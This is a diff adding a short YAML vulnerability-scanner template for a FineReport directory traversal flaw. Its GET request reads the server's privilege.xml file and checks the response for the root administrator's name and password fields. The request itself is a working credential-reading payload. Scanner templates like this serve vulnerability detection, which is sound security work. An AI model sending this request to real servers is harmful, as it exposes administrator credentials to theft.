@@ -1,0 +1,25 @@
+id: finereport-directory-traversal
+info:
+  name: 'finereport-directory-traversal'
+  author: xlens
+  severity: medium
+  reference:
+  - http://foreversong.cn/archives/1378
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/report/ReportServer?op=chart&cmd=get_geo_json&resourcepath=privilege.xml'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - <rootManagerName>
+  - type: word
+    part: body
+    words:
+    - <rootManagerPassword>
